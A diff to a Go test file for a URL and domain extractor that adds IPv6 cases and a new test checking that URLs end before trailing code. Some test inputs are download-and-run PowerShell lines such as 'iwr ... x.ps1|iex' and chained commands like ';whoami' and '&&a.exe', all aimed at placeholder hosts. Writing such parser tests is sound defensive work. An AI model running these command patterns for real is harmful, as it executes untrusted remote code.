@@ -18,13 +18,12 @@ func TestHosts(t *testing.T) {
 	for _, u := range []string{
 		"http://example.com", "HTTPS://Example.com:8080/a?b=#c", "http://localhost/x", "http://192.0.2.1:80", "http://3232235777/x",
 		"http://my_host.example.com/x", "http://_a.example.com", "http://a-b.example.com./x", "http://example.com/#xampl#.com", "http://example.com?a=#",
-		"http://user:p$s!@example.com/x", "http://a#b@example.com", "http://[2001:db8::1", "http://%h%/x", "http://a%62c.example.com",
+		"http://user:p$s!@example.com/x", "http://a#b@example.com", "http://[2001:db8::1]:80/x", "http://[::1]", "http://[2001:db8::1", "http://%h%/x", "http://a%62c.example.com",
 		"http://b\u00fccher.example/x", "http://\u4f8b\u3048\u3002\u30c6\u30b9\u30c8/x", "http://\U0001f4a9.example.com", "http://xn--bcher-kva.example",
 		"http://$h/x", "http://${h}/x", "http://$env:h/x", "http://a$n.example.com/x", "http://!h!/x", "http://{0}/x", "http://a{12}.example.com/x",
 		"http://exa`mple.com/x", "http://exa^mple.com/x",
 		// The host ends before the character.
-		"http://example.com#top", "http://192.0.2.1#top", "http://localhost:80#top", "http://example.com|iex", "http://example.com,http://example.net",
-		"http://a.example.com}", "http://example.com;iex",
+		"http://example.com#top", "http://192.0.2.1#top", "http://localhost:80#top",
 	} {
 		if got := find("x " + u + " y"); !slices.Equal(got, []string{"url " + u}) {
 			t.Errorf("Find(%q) = %q", u, got)
@@ -50,8 +49,45 @@ func TestHosts(t *testing.T) {
 	}
 }
 
+// TestURLEnds: the code behind a URL is no part of it.
+func TestURLEnds(t *testing.T) {
+	const u = "url http://example.com/a"
+	for text, want := range map[string]string{
+		"iwr http://example.com/x.ps1|iex":             "url http://example.com/x.ps1",
+		"http://example.com|iex http://localhost|iex":  "url http://example.com, url http://localhost",
+		"http://example.com/a;whoami":                  u,
+		"&{http://example.com/a}":                      u,
+		"http://example.com/a.exe&&a.exe":              "url http://example.com/a.exe",
+		"http://example.com/a?b=1&c=2":                 "url http://example.com/a?b=1&c=2",
+		"http://example.com/a,http://example.org/b":    u + ", url http://example.org/b",
+		"http://example.com/a{b}":                      u,
+		"http://example.com/a`n http://example.org`n":  u + ", url http://example.org",
+		"http://example.com/a^|iex":                    u,
+		`\"http://example.com/a\"`:                     u,
+		"http://example.com/a,b.example.org":           u + ", domain b.example.org",
+		"http://ex|mple.com/a http://ex{mple.com/a":    "",
+		"http://example.com/a/*http://example.org/b/*": "url http://example.com/a/, url http://example.org/b/*",
+		"'http://example.com/a@http://example.org/b'":  u + ", url http://example.org/b",
+		"'http://example.com/a,http://example.org/b'":  u + ", url http://example.org/b",
+		"'http://example.com/a;http://example.org/b'":  u + ", url http://example.org/b",
+		"'http://example.com/a|http://example.org/b'":  u + ", url http://example.org/b",
+		"http://example.com/a?u=http://example.org/b":  "url http://example.com/a?u=http://example.org/b",
+		"'http://example.com/a;b,c&d=1'":               "url http://example.com/a;b,c&d=1",
+		"\"http://example.com/a;b,c&d=1\"":             "url http://example.com/a;b,c&d=1",
+		"\"iwr http://example.com/a;b\"":               u,
+		"http://example.com/{0}/${h}/$h/x;y":           "url http://example.com/{0}/${h}/$h/x",
+		"http://example.com/{0:x}/{1,2}}":              "url http://example.com/{0:x}/{1,2}",
+		"[http://[2001:db8::1]:80/x] http://[::1]|iex": "url http://[2001:db8::1]:80/x, url http://[::1]",
+		"http://user@[::1]/x;b":                        "url http://user@[::1]/x",
+	} {
+		if got := strings.Join(find(text), ", "); got != want {
+			t.Errorf("Find(%q)\n got %s\nwant %s", text, got, want)
+		}
+	}
+}
+
 func TestManyHosts(t *testing.T) {
-	for _, unit := range []string{"http://#", "http://a", "http://a.", "http://a@", "http://$", "http://!a", "http://{0", "http://a#/", "http://a.com#", "a.", "a@", "!", "{", "$"} {
+	for _, unit := range []string{"http://#", "http://a", "http://a.", "http://a@", "http://$", "http://!a", "http://{0", "http://a#/", "http://a.com#", "http://a.com|", "http://a.com,", "http://a.com/*", "http://[", "http://a@[::1", "|", "{0", "${", "a.", "a@", "!", "{", "$"} {
 		start := time.Now()
 		find("http://" + strings.Repeat(unit, (1<<20)/len(unit)))
 		if d := time.Since(start); d > 5*time.Second {
